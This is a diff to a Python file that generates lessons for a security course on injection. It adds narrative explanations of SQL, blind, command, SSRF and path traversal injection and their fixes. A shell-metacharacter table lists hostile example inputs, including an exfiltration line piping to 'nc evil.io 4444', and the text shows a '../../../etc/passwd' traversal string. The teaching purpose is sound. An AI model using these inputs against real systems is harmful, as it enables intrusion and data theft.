@@ -185,12 +185,15 @@ for name in ["report.pdf", "../../../etc/passwd", "photos/../report.pdf", "/etc/
 ''', long=True)
 
 K.lesson('idea', 'Injection: when data is read as code', f'''
-{talk('Injection is one idea behind many attacks. A program builds a command in some language, SQL for a database, shell for the operating system, a file path, a URL, an LDAP query or a template, and it pastes user input into that command. If the input contains characters that mean something in that language, such as a quote, a semicolon or two dots, the input stops being data and becomes part of the command. The first public write up of SQL injection was by Jeff Forristal, writing as rain.forest.puppy, in the hacker magazine Phrack in December 1998. Since then injection has caused some of the largest breaches on record. Albert Gonzalez and his group used SQL injection to get into Heartland Payment Systems and steal about 130 million card numbers in 2008, and he was sentenced to 20 years in prison. In 2015 teenagers used SQL injection on the UK telecom TalkTalk and took data on about 157000 customers, and the regulator fined the company 400000 pounds. In 2023 the Cl0p group used a SQL injection in the MOVEit file transfer product to steal data from thousands of organisations. Injection was number one in the OWASP Top 10 from 2010 to 2017, third in 2021 and fifth in 2025, so it is falling as frameworks make the safe way the default. The cure is always the same principle: keep code and data apart, using an interface that cannot confuse them, such as a parameterised query or an argument list.')}
-{src('rain.forest.puppy (Jeff Forristal), NT Web Technology Vulnerabilities, Phrack 54 (1998), OWASP SQL Injection Prevention, Query Parameterization, OS Command Injection Defense, SSRF Prevention and Path Traversal pages, MITRE CWE-89, CWE-78, CWE-918, CWE-22, CWE-502, US DOJ press releases on Albert Gonzalez (2009 and 2010) and Paige Thompson (2019 and 2022), UK ICO penalty notice to TalkTalk (2016), NVD CVE-2014-6271 (Shellshock), CVE-2021-41773 (Apache path traversal), CVE-2023-34362 (MOVEit), AWS documentation on IMDSv2 (2019), Python documentation for sqlite3, subprocess, shlex and ipaddress.')}
-{safe('All databases, shells and networks on this page are simulations inside Python: an in memory SQLite database, a text splitter that shows what a shell would do, and a dictionary instead of DNS. Practise on DVWA, OWASP Juice Shop or PortSwigger Web Security Academy labs, never on real sites.')}
+<h3>&ldquo;And underneath: We love you&rdquo;</h3>
+<p>A family orders a cake by telephone. &ldquo;Please write on it: Happy Birthday Anna. And underneath: We love you.&rdquo; On Saturday the box is opened. On the cake, in beautiful pink icing, it says: &ldquo;Happy Birthday Anna and underneath we love you&rdquo;.</p>
+<p>The confectioner did nothing wrong. She wrote down what she heard. In one sentence there were two different things: what is to be on the cake, and what she is to do. She could not keep them apart.</p>
+<p>This is injection. A program gets a sentence in which orders and contents are mixed. Usually this is harmless, just like the cake. But the other way round it is dangerous: when something that was meant as contents is suddenly understood as an order.</p>
 {wwh('<b>Injection</b> happens when untrusted input is put into a command, query or path in a way that lets the input change the command’s structure instead of only filling in a value.',
      'An injection often gives the attacker the full power of the interpreter behind the app: every row of the database, any shell command, any file, or any address the server can reach.',
      'Never build commands by string concatenation. Use parameterised queries, argument lists without a shell, allow lists of expected values, path checks after normalising, and address checks after resolving. Run with least privilege so a mistake is contained.')}
+<h3>The same mistake in seven languages</h3>
+<p>A program often talks to others: to a database, to the operating system, to another server, to the browser. Each of them has a language of its own, and in every language there are signs that mean something. If you put together a sentence out of your own words and somebody else&rsquo;s, the foreign words can contain such signs.</p>
 {table(['Injection type', 'Interpreter', 'Dangerous characters', 'Main fix', 'CWE'], [
     ['SQL injection', 'Database', "<code>' \" ; -- /* */</code>", 'Parameterised queries', 'CWE-89'],
     ['OS command injection', 'Shell', '<code>; &amp; | ` $( )</code> and newline', 'Argument list, no shell, allow lists', 'CWE-78'],
@@ -199,12 +202,25 @@ K.lesson('idea', 'Injection: when data is read as code', f'''
     ['XSS (next chapter)', 'The browser', '&lt; &gt; &quot; and javascript:', 'Context aware output encoding, CSP', 'CWE-79'],
     ['Template injection', 'Template engine', '{{{{ }}}} and engine syntax', 'Never let users write templates', 'CWE-1336'],
     ['Log4Shell style lookups', 'Logging library', '${{jndi:...}}', 'Patch, disable lookups', 'CWE-917']])}
+<h3>Read the fourth column</h3>
+<p>The remedy in it is always the same, only with different names: hand over order and contents separately. On the form of the confectioner&rsquo;s there are two fields today. &ldquo;Text on the cake&rdquo; and &ldquo;Instructions for the kitchen&rdquo;. Whatever somebody writes into the first field gets onto the cake. Even if it says &ldquo;Please add candles&rdquo;.</p>
+{safe('All databases, shells and networks on this page are simulations inside Python: an in memory SQLite database, a text splitter that shows what a shell would do, and a dictionary instead of DNS. Practise on DVWA, OWASP Juice Shop or PortSwigger Web Security Academy labs, never on real sites.')}
+{src('rain.forest.puppy (Jeff Forristal), NT Web Technology Vulnerabilities, Phrack 54 (1998), OWASP SQL Injection Prevention, Query Parameterization, OS Command Injection Defense, SSRF Prevention and Path Traversal pages, MITRE CWE-89, CWE-78, CWE-918, CWE-22, CWE-502, US DOJ press releases on Albert Gonzalez (2009 and 2010) and Paige Thompson (2019 and 2022), UK ICO penalty notice to TalkTalk (2016), NVD CVE-2014-6271 (Shellshock), CVE-2021-41773 (Apache path traversal), CVE-2023-34362 (MOVEit), AWS documentation on IMDSv2 (2019), Python documentation for sqlite3, subprocess, shlex and ipaddress.')}
 ''', kw=['injection', 'code versus data', 'SQL injection', 'command injection', 'path traversal', 'SSRF', 'template injection', 'Phrack', 'rain.forest.puppy', 'Heartland', 'Albert Gonzalez', 'TalkTalk', 'MOVEit'])
 
 K.lesson('sqli', 'SQL injection and parameterised queries', f'''
-{talk('Most web apps store their data in a relational database and talk to it in SQL. A login form might check a user like this: select the row where name equals what was typed and password hash equals what was computed. If the code builds that query by pasting the typed name between quotes, a name containing a quote ends the string early. The attacker can then add SQL of their own. Typing alice followed by a quote and two dashes logs in as alice, because the two dashes start a comment and the password check disappears. Typing a quote, OR, and a condition that is always true returns every row. With UNION, the attacker can bolt the results of a second query onto the first and read other tables, such as card numbers. On some databases stacked queries even allow deleting tables or running operating system commands. The well known xkcd comic from 2007 about a boy whose name ends with a DROP TABLE Students command made this famous outside security. The fix is the parameterised query, also called a prepared statement. The query text with placeholders is sent first and parsed, and the values are sent separately. The database already knows the shape of the query, so a quote in a value is just a character. Escaping input by hand is fragile and has been bypassed many times through character set tricks. Object relational mappers such as Django’s ORM and SQLAlchemy parameterise for you, but raw query features inside them can bring the bug back.')}
+<h3>Mr D&rsquo;Angelo cannot log in</h3>
+<p>Databases are asked questions in a language that is called SQL. &ldquo;Give me the row in which the name is &rsquo;Rossi&rsquo;.&rdquo; The name stands between two apostrophes, so that the database knows where it begins and where it ends.</p>
+<p>Now somebody comes whose name is D&rsquo;Angelo. The program puts his name in the middle, and it now says: the name is <code>'D'Angelo'</code>. The database reads the first apostrophe: a name begins. Then a D. Then another apostrophe: the name is over. And then there is <code>Angelo'</code>, and it does not know what that is supposed to mean. There is an error message.</p>
+<p>Mr D&rsquo;Angelo has not attacked anybody. He has a perfectly ordinary name. But he has shown that his name does not stay in the field meant for it. And if one letter can get out, whole sentences can.</p>
 {viz('cysqli')}
+<h3>What the animation shows</h3>
+<p>It shows what happens when what gets out is not half a surname, but a meaningful continuation of the question. In the middle there are small coloured tiles. This is how the database sees the sentence. Watch which part it regards as a name and which as an order. The end of the question, in which the password is checked, is suddenly only a remark.</p>
+<p>Then switch at the bottom to &ldquo;parameterised query&rdquo;. The same input, the same characters. But now the whole thing lies in a single tile. The database first received the question, with a gap in it. It read it, understood it and closed it. Only then does the content for the gap come. Whatever it says, the question no longer changes.</p>
 {run('sqli_demo')}
+<h3>Five parts</h3>
+<p>Part 1 is a normal login. Parts 2 to 4 show what the wrong way of building leads to: in without a password, all the rows at once, and in part 4 even the contents of quite a different table. In part 5 the very same inputs go to the repaired version. Two empty brackets. &ldquo;Treated as plain text, no match.&rdquo; There just is no person with such an odd name.</p>
+<p>The repair is one line. It is not longer than the wrong version. In 2008 about 130 million card numbers were stolen because it was missing somewhere.</p>
 {fxs(fx('Why OR 1=1 returns everything', 'WHERE a OR TRUE &equiv; TRUE', 'AND binds tighter than OR, so the injected OR makes the whole condition true for every row.', key=True),
      fx('UNION rule', 'columns(query 1) = columns(query 2)', 'Attackers first find the column count, for example with ORDER BY n until an error appears.'))}
 {attack([
@@ -213,22 +229,33 @@ K.lesson('sqli', 'SQL injection and parameterised queries', f'''
     ['Stacked queries to modify data', 'Drivers that run one statement per call, no admin rights for the app user'],
     ['Error messages that reveal table names', 'Generic error pages, detailed errors only in server logs'],
     ['Encoding tricks to beat hand written escaping', 'Do not escape by hand, and add allow lists for things like column names in ORDER BY']])}
+<h3>The second lock</h3>
+<p>Look at the second row in the box. The database user with which the website works should only be allowed to do what the website needs. The page that shows opening hours does not need to be able to read card numbers. If the first lock fails, there is nothing in the room.</p>
 {note('Placeholders work for values only. Table names, column names and sort directions cannot be parameters, so check them against a fixed allow list in code.')}
 ''', kw=['SQL injection', 'SQLi', 'parameterised query', 'prepared statement', 'UNION attack', 'tautology', 'comment injection', 'stacked queries', 'ORM', 'escaping', 'least privilege', 'Bobby Tables'])
 
 K.lesson('blind', 'Blind SQL injection: leaking data one bit at a time', f'''
-{talk('Sometimes an injectable page shows no data and no errors. It might only say found or not found, or show the same page either way. That is still enough. In boolean based blind injection, the attacker injects a condition and watches which of the two answers comes back, which is one bit of information per request. Asking whether the first character of the admin’s token has a code above 79, then above 103, and so on, is a binary search, and it finds any printable character in at most seven requests. In time based blind injection, the attacker makes the database pause, for example with SLEEP(5), only when a condition is true, and measures how long the reply takes, so even an identical page leaks information. Tools such as sqlmap, first released in 2006, automate all of this and can dump a whole database through a single vulnerable parameter. Defenders sometimes think that hiding error messages makes injection harmless. Blind injection shows it does not: the only real fix is to remove the injection itself with parameterised queries. Rate limits and web application firewalls slow the attack and raise alerts, which is useful as a second layer.')}
+<h3>Higher, lower</h3>
+<p>Children play this game: I am thinking of a number between 1 and 100. &ldquo;Is it more than 50?&rdquo; &ldquo;Yes.&rdquo; &ldquo;More than 75?&rdquo; &ldquo;No.&rdquo; After seven questions at most you have it, although each answer consists of just one word.</p>
+<p>Some people say about their website: &ldquo;Even if there is a gap, you do not see anything. There is no error message, only &rsquo;found&rsquo; or &rsquo;not found&rsquo;.&rdquo; But &ldquo;found&rdquo; and &ldquo;not found&rdquo; are exactly &ldquo;yes&rdquo; and &ldquo;no&rdquo;. Whoever can ask a question to which the answer is yes or no can find out everything. It just takes a little longer.</p>
 {viz('cyblind')}
+<h3>Seven questions for one character</h3>
+<p>There are 95 characters that you can type. The animation halves each time: 95, 48, 24, 12, 6, 3, 2, 1. Choose the last character in the list, and it needs only six. It is never more than seven.</p>
 {run('blind_sqli')}
+<p>First it finds out in five questions that the secret has 5 characters. Then come seven per character. After 40 questions everything is there. If you tried every character one after the other, it would have been up to 95 per place.</p>
 {fxs(fx('Questions per character', 'q = &lceil;log<sub>2</sub> n&rceil;', 'n = 95 printable characters: &lceil;6.57&rceil; = 7. Bytes 0 to 255: 8.', key=True),
      fx('Questions for a secret', 'Q &asymp; L &times; &lceil;log<sub>2</sub> n&rceil; + (questions to find L)', 'A 32 character token: about 32 &times; 7 = 224 requests.', key=True),
      fx('Time based cost', 'T &asymp; Q &times; (delay &times; P(true) + normal time)', '224 questions, half of them true with a 5 s delay: about 560 s plus normal time.'))}
 {deep('Information theory view', '<p>Each yes or no answer gives at most one bit. A secret with H bits of entropy needs at least H answers on average, whatever the method. A random 32 character token over 95 symbols holds 32 &times; log<sub>2</sub> 95 &asymp; 210 bits, so binary search, at 224 questions, is close to the best possible. Out of band techniques, such as making the database send a DNS lookup that carries data, can leak many bits per request.</p>')}
+<h3>What follows from this for you</h3>
+<p>Hiding error messages is right, but it is not a repair. It is a curtain in front of the hole. The first formula in the box shows how little the curtain is worth: 224 questions for a long secret, a matter of seconds.</p>
+<p>It does have one advantage: somebody who asks 224 almost identical questions within a minute makes a noise. In the log this looks like nothing a human being would do. So a curtain and somebody who listens. And above all, close the hole.</p>
 ''', kw=['blind SQL injection', 'boolean based', 'time based', 'SLEEP', 'binary search', 'sqlmap', 'out of band', 'information leakage', 'WAF'])
 
 K.lesson('command', 'OS command injection', f'''
-{talk('Some features call operating system commands: a network tool that pings an address, an image converter, a backup script. If the code builds a command line by pasting user input into it and runs it through a shell, the shell’s special characters become weapons. A semicolon ends one command and starts another, two ampersands run a second command if the first succeeds, a pipe sends output into another program, and backticks or dollar brackets run a command and paste its output. So an address field holding 8.8.8.8 followed by a semicolon and cat /etc/passwd runs two commands. Command injection usually gives the attacker the full rights of the web server process, which is why it is rated among the most severe flaws. It also appears in surprising places. Shellshock, disclosed in September 2014 and found by Stéphane Chazelas, was a flaw in the bash shell itself: text in an environment variable that looked like a function definition could carry extra commands, and web servers passed request headers to scripts as environment variables, so a single crafted header could run commands on millions of servers. Home routers and other devices with web admin pages are full of command injection bugs, and botnets such as Mirai variants use them to spread. The defences are simple. Prefer a library function over a command. If a command is needed, pass an argument list with no shell, which in Python means subprocess.run with a list and shell=False, so no character is special. Validate input against a strict allow list, such as a real IP address.')}
-{run('command_injection')}
+<h3>The note for the student helper</h3>
+<p>A family has a student who does small errands. In the morning there is a list in the kitchen, and she works through it line by line. One day the grandfather is asked: &ldquo;What do we need from the shop?&rdquo; He writes on the list himself: &ldquo;Milk&rdquo;. Then he adds a new line: &ldquo;And bring my car to the garage.&rdquo; When the father comes home, the car is gone. He only wanted to know what they needed from the shop.</p>
+<p>The operating system has such a helper too, the shell. It gets a line of text and does what it says. And it knows signs which mean: &ldquo;Now comes the next errand.&rdquo;</p>
 {table(['Shell character', 'Meaning', 'Example'], [
     ['<code>;</code>', 'Run the next command after this one', '<code>8.8.8.8; id</code>'],
     ['&amp;&amp;', 'Run the next if this one succeeds', '8.8.8.8 &amp;&amp; id'],
@@ -236,6 +263,13 @@ K.lesson('command', 'OS command injection', f'''
     ['|', 'Pipe output into another program', '8.8.8.8 | nc evil.io 4444'],
     ['`cmd` or $(cmd)', 'Run cmd and paste its output', '$(whoami)'],
     ['newline', 'Ends a command, like <code>;</code>', '8.8.8.8%0aid in a URL']])}
+<h3>Where does this happen</h3>
+<p>For example on a page on which you can check whether a computer is reachable. You type in an address, and the page puts together a line from it: &ldquo;ping, and then what was typed in&rdquo;. If somebody types only an address, everything is fine. The column &ldquo;Meaning&rdquo; in the table shows how many ways there are to add a second line.</p>
+{run('command_injection')}
+<p>The program does not run anything. It only shows how the helper would divide up the line. With the first input there is one errand. With the second there are two. With the third there are three. Nobody planned these errands. They were in the field for the address.</p>
+<h3>Two repairs, one after the other</h3>
+<p>At the bottom you see first the better one: the program no longer gives the helper a text, but a list with finished envelopes. &ldquo;Errand: ping. First envelope: -c. Second: 1. Third: the address.&rdquo; Whatever is in the third envelope is an address, and if it is not one, there is an error message. No new line can come out of an envelope.</p>
+<p>The second is checking beforehand: does this look like an address? If not, it is rejected at the door. Do both. The first removes the mistake, the second catches nonsense.</p>
 {versus('Three ways to run a program from Python', ['', 'os.system(text)', 'subprocess.run(text, shell=True)', 'subprocess.run([args], shell=False)'], [
     ['Uses a shell', 'Yes', 'Yes', 'No'],
     ['Special characters active', 'Yes', 'Yes', 'No, each list item is one argument'],
@@ -245,42 +279,62 @@ K.lesson('command', 'OS command injection', f'''
 ''', kw=['command injection', 'OS command injection', 'shell metacharacters', 'Shellshock', 'CVE-2014-6271', 'subprocess', 'shell=False', 'shlex.quote', 'allow list', 'CWE-78'])
 
 K.lesson('ssrf', 'Server side request forgery and the cloud metadata service', f'''
-{talk('Many apps fetch URLs on a user’s behalf: link previews, webhooks, importing a file from a URL, or rendering a PDF from a web page. In server side request forgery the attacker gives the server a URL that points somewhere the attacker could never reach directly, because the request now comes from inside the network. Targets include internal admin panels, databases with web interfaces, and above all the cloud metadata service. Every virtual machine in AWS, Azure and Google Cloud can ask a special address, 169.254.169.254, for information about itself, including temporary credentials for the role it runs as. In 2019 an attacker used an SSRF through a misconfigured web application firewall at Capital One to read those credentials, then used them to copy data on about 106 million people in the United States and Canada from cloud storage. She was convicted in 2022. AWS responded by releasing IMDSv2 in November 2019, which requires a PUT request to get a session token first, something a simple SSRF usually cannot send. SSRF filters are hard to get right because addresses can be written in many ways: 127.0.0.1 can also be written as 2130706433, as 0x7f000001, or as the IPv6 address ::ffff:127.0.0.1, and a public domain name can point to a private address. Some attackers use DNS rebinding, where a name resolves to a public address when checked and a private one when fetched, or redirects from an allowed site to an internal one. The robust approach is to resolve the name once, check the resulting address against blocked ranges, connect to exactly that address, refuse redirects, and where possible only allow a short list of known destinations.')}
+<h3>The page boy in the hotel</h3>
+<p>In a big hotel there is a page boy in uniform. Guests can send him: &ldquo;Please fetch me the newspaper from the kiosk.&rdquo; He goes. With his uniform he gets in everywhere: the kitchen, the office, the room with the safe. One day a guest says: &ldquo;Please fetch me the envelope from the desk in the office.&rdquo; The guest would never get into the office. The page boy goes, takes the envelope and brings it upstairs on a silver tray.</p>
+<p>Many websites have such a page boy. &ldquo;Give us the address of a picture, and we will show a preview.&rdquo; The server sets off and fetches it. But the server stands inside the building, behind the firewall. There are doors that it can reach and nobody else can.</p>
 {viz('cyssrf')}
-{run('ssrf_guard')}
+<h3>The envelope in the cloud</h3>
+<p>In the cloud each rented machine has a special address where it can ask who it is, and it gets a key of its own there. Only the machine itself can ask. In the animation the page boy is sent there, and he brings the key along as a &ldquo;picture&rdquo;.</p>
+<p>In 2019 data about 106 million bank customers was lost in a chain of events in which this was one link.</p>
+<p>Now turn on the check. Before he sets off, the page boy looks at where the address really leads. Inside our own building? Then he stays where he is.</p>
 {table(['Address range', 'What it is', 'Why block it'], [
     ['127.0.0.0/8, ::1', 'Loopback, the server itself', 'Local admin and debug services'],
     ['10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16', 'Private networks (RFC 1918)', 'Internal services'],
     ['169.254.0.0/16', 'Link local, includes 169.254.169.254', 'Cloud metadata and credentials'],
     ['fc00::/7, fe80::/10', 'IPv6 private and link local', 'Same reasons, often forgotten'],
     ['0.0.0.0', 'Unspecified', 'Often means this host']])}
+<h3>Addresses in disguise</h3>
+<p>A forgetful doorman has a list: &ldquo;Do not go to office 12.&rdquo; The guest says: &ldquo;To the room to the left of the lift on the first floor.&rdquo; That is office 12. It was not on the list.</p>
+{run('ssrf_guard')}
+<p>Go through the lines. The third is a name behind which there is an internal address. The fourth looks like a perfectly normal page on the internet and leads back to the machine itself. The fifth is a single long number, and it is the same machine again. That is why the program never compares the text. It first works out where the way leads and then decides.</p>
 {fxs(fx('One number IPv4', 'n = a &middot; 2<sup>24</sup> + b &middot; 2<sup>16</sup> + c &middot; 2<sup>8</sup> + d', '127.0.0.1: 127 &times; 16777216 + 1 = 2130706433. Filters that match text miss it.', key=True))}
+<p>The last sentence of the output is important too. If you check first and then ask again for the way, somebody could have moved the signpost in the meantime. So go to exactly the address you checked.</p>
 ''', kw=['SSRF', 'server side request forgery', 'cloud metadata', '169.254.169.254', 'IMDSv2', 'Capital One', 'DNS rebinding', 'redirects', 'RFC 1918', 'link local', 'allow list', 'CWE-918'])
 
 K.lesson('paths', 'Path traversal, deserialisation and template injection', f'''
-{talk('Path traversal is injection into file names. An app that serves files from an uploads folder by gluing the requested name onto the folder path can be asked for dot dot slash dot dot slash etc slash passwd, and the operating system follows the dots up out of the folder. In October 2021 Apache HTTP Server 2.4.49 shipped with a path normalisation bug, CVE-2021-41773, that allowed exactly this with URL encoded dots, and attackers were exploiting it within days. The fix in code is to normalise the full path first and then check that it still lies inside the intended folder, or better, never use user input as a path at all and look files up by an id. Two related bugs belong in the same family. Insecure deserialisation happens when an app turns attacker supplied bytes back into objects with a format that can run code while loading, such as Python’s pickle or Java’s native serialisation. Loading a pickle from an untrusted source is the same as running the attacker’s program, so use JSON for untrusted data. Server side template injection happens when user input is placed into a template, for example a Jinja2 or Twig template, instead of being passed as a value to it. Template languages can call functions, so an attacker who types template syntax can often reach code execution. The lesson is the same as for SQL: user input must only ever fill a slot, never become part of the program.')}
+<h3>Two floors up and then left</h3>
+<p>In an archive visitors may look at the folders on the table in the reading room. A visitor writes on the order slip: &ldquo;The folder that is on the table, then two floors up, second door, the red one.&rdquo; The assistant follows the description step by step. It led from the table out of the reading room, up to the director&rsquo;s office.</p>
+<p>In file names there is a sign for &ldquo;one floor up&rdquo;, namely two dots. If a page takes a file name from outside and hangs it on to its own folder, somebody can walk out of the folder.</p>
 {run('path_traversal')}
+<p>Look at the two columns. The wrong way follows every description and ends up at <code>/etc/passwd</code>. The right way first works out where you would end up, and then asks: is this still inside the reading room? Look at the third line. There are two dots in there as well, and it is still allowed, because at the end you are standing in the right room. So it is not about forbidding the two dots. It is about looking at the destination.</p>
 {steps('Safe file serving', [
     'Prefer an id: store files under random names and map ids to them in a database.',
     'If a name is needed, allow only a strict pattern, for example letters, digits, dash and one dot.',
     'Join with the base folder and normalise the result (resolve .. and symlinks).',
     'Check that the result is still inside the base folder.',
     'Run the app with a user that can read only that folder.'])}
+<h3>The best one is at the top</h3>
+<p>Do not let anybody describe a way at all. Visitors get numbers, and only the assistant knows on which shelf number 4471 is. This is better than any check, because there is nothing to check.</p>
+<h3>Two relatives</h3>
+<p>There are formats in which you do not only store data but also building instructions, and when you open the parcel, it assembles itself. If you open such a parcel from a stranger, you have carried out their instructions. That is why Python says in its own manual: never open a pickle file from an unknown source. And templates in which there are gaps to be filled in should be written by you, never by the visitors.</p>
 {note('Python’s pickle documentation carries a warning: never unpickle data received from an untrusted or unauthenticated source. The same applies to yaml.load without SafeLoader, and to Java ObjectInputStream.')}
 ''', kw=['path traversal', 'directory traversal', 'dot dot slash', 'CVE-2021-41773', 'normpath', 'commonpath', 'insecure deserialisation', 'pickle', 'server side template injection', 'SSTI', 'Jinja2', 'CWE-22', 'CWE-502'])
 
 K.lesson('versus', 'Injection defences compared', f'''
-{talk('Students often list input validation as the fix for injection. It helps, but it is not the main defence, because what counts as dangerous depends on where the data goes. The main defence is to use an interface that keeps data apart from code for that particular interpreter. Validation and least privilege come next, and a web application firewall is a safety net, not a cure.')}
+<h3>Five helpers, only one of whom repairs</h3>
+<p>When asked about a remedy for injection, almost everybody first answers: &ldquo;Check the input.&rdquo; It is not wrong, but it is not the main thing. Mr D&rsquo;Angelo&rsquo;s name is a valid input. If you forbid the apostrophe, you have annoyed him and not repaired the mistake.</p>
 {versus('Defences against injection', ['', 'Parameterised API', 'Allow list validation', 'Escaping or quoting', 'WAF', 'Least privilege'], [
     ['Idea', 'Send code and data separately', 'Accept only known good input', 'Neutralise special characters', 'Block known attack patterns in traffic', 'Limit what a successful attack can do'],
     ['Strength', 'Removes the bug class', 'Strong for simple fields', 'Fragile, depends on context', 'Easily bypassed by encoding', 'Contains damage'],
     ['Example', 'cursor.execute(sql, params)', 'ipaddress.ip_address(x)', 'shlex.quote(x)', 'ModSecurity with OWASP CRS', 'App DB user without DROP rights'],
     ['Role', 'First choice', 'Add on top', 'Last resort', 'Second layer, alerting', 'Always']],
     'Parameterise first, validate second, run with least privilege always, and treat a WAF as an alarm and a speed bump.')}
+<p>In the row &ldquo;Role&rdquo; you can see the order. Two fields on the form come first. Then comes checking. Then, always, as few rights as possible. The filter in front of the building, the WAF, is a bouncer who knows a few faces. He gives you time on the day on which a new gap becomes known. Do not sleep behind him.</p>
 ''', kw=['comparison', 'input validation', 'WAF', 'ModSecurity', 'escaping', 'defence in depth'])
 
 K.lesson('levels', 'From beginner to expert', f'''
-{talk('A beginner understands that a website must never trust what people type. A college student can exploit SQL injection in a lab, write the parameterised fix, and explain blind injection with binary search. A professional finds injection in code reviews and tests, builds safe database layers and SSRF protected fetchers, and tunes WAF rules. Researchers build static analysis that tracks tainted data from input to dangerous functions, and study new injection surfaces such as prompts to large language models.')}
+<h3>Learning to read contracts</h3>
+<p>At first you read a contract and understand the words. Later you notice where something has been left open. Even later you see that two harmless sentences together mean something that nobody wanted. In code there are the same three stages, and the third one takes years.</p>
 {ladder(
     '<p>Know that typed input can attack a program, and that a site leaking passwords or card numbers often had an injection bug.</p>',
     '<p>SQL injection with comments, tautologies and UNION, parameterised queries, blind injection by binary search, command injection and argument lists, SSRF and address checks, path traversal.</p>',
@@ -289,9 +343,24 @@ K.lesson('levels', 'From beginner to expert', f'''
 {grow('Explain why a website must not trust typed input.',
       'Exploit and fix injection bugs in lab code.',
       'Find injection at scale with tools and analysis.')}
+<p>By the way, the newest member of this family understands no computer language at all. If a language model reads an email in which it says &ldquo;Now do the following&rdquo;, it faces the confectioner&rsquo;s problem again: is this content or an order? For this there are not yet two separate fields. There is a separate subject about it on this site.</p>
 ''', kw=['beginner', 'expert', 'taint analysis', 'sqlmap', 'prompt injection', 'SAST'])
 
 K.lesson('recap', 'Chapter summary', f'''
+<h3>A second example: the summer courses in Urbino</h3>
+<p class="story-note"><em>This story is made up to show the idea. The people in it are not real.</em></p>
+<p>In an Italian town on a hill there are courses in paper making and bookbinding every summer. You register on a website. In April Chiara, who runs the office, gets a phone call. Paolo D&rsquo;Angelo has been trying to register for three days. Each time there is a white page with a strange line in English on which the word &ldquo;syntax&rdquo; appears.</p>
+<p>Chiara tries it herself with her own name. It works. With his it does not. She notices the apostrophe and tells the man who built the page: &ldquo;Could you please allow apostrophes?&rdquo; He is about to write a line that simply deletes the character. Then he stops.</p>
+<p>If the apostrophe can break the question, then the name is part of the question. He looks at the code. Eleven places where a sentence is put together from pieces. The registration, the search for courses, the login of the teachers. He pictures what somebody with less good intentions than Paolo would have been able to do in three years.</p>
+<p>He rewrites the eleven places. It takes an afternoon. The question first, with a gap, then the content. In one place this does not work, because there the visitor chooses which column to sort by, and a column is not content. There he makes a short list: &ldquo;by date, by price, by name&rdquo;, and anything else is ignored.</p>
+<p>And he looks at the database user. It was allowed to do everything, including deleting tables, because this had been the simplest thing at the time. Now it can read courses and write registrations.</p>
+<p>In the evening Chiara rings Paolo D&rsquo;Angelo and registers him. As a thank you he gets the course at half price. He asks what for. &ldquo;For your surname,&rdquo; she says.</p>
+<h3>A wrong belief: &ldquo;We simply filter out the dangerous characters&rdquo;</h3>
+<p>It sounds sensible, and every generation of programmers has tried it. The trouble starts with the question which ones those are. For the database it is the apostrophe, for the shell the semicolon, for the browser the angle bracket, for the file system the dots. Then the same character comes in a different spelling, encoded, doubled. Then comes a list that is one character too short.</p>
+<p>And on the other side there are people. Names have apostrophes, companies have an ampersand, and in a comment somebody may write <code>if a &lt; b</code>. A filter annoys the honest ones and only slows down the others. Two separate fields annoy nobody.</p>
+<h3>What you should take with you</h3>
+<ul><li>Injection means: content was read as an order.</li><li>The remedy is always the same: hand over the order and the content separately.</li><li>&ldquo;Found&rdquo; and &ldquo;not found&rdquo; are enough to read out everything. 7 questions per character.</li><li>A finished list of envelopes instead of a line of text for the shell.</li><li>If your server fetches something for others, look at where the way really leads, and not at what it says.</li><li>For file names what counts is the destination and not the dots. Even better are numbers.</li><li>An apostrophe that causes an error is a present. Take it seriously.</li></ul>
+<p>Something for today: if you look after a website or a small program with a search field yourself, type in the name O&rsquo;Brien. Only that. If a page appears that says there is nothing, all is well. If an error message comes or a white page, then you have found something that you should repair this week. Do this only on your own pages.</p>
 {recap([
     '<b>Injection</b>: input pasted into a command becomes code. First described for SQL in Phrack in 1998. Heartland, TalkTalk and MOVEit show the cost.',
     '<b>SQL injection</b>: quote plus comment, OR always true, UNION to read other tables. Fix: parameterised queries, allow lists for names, least privilege.',
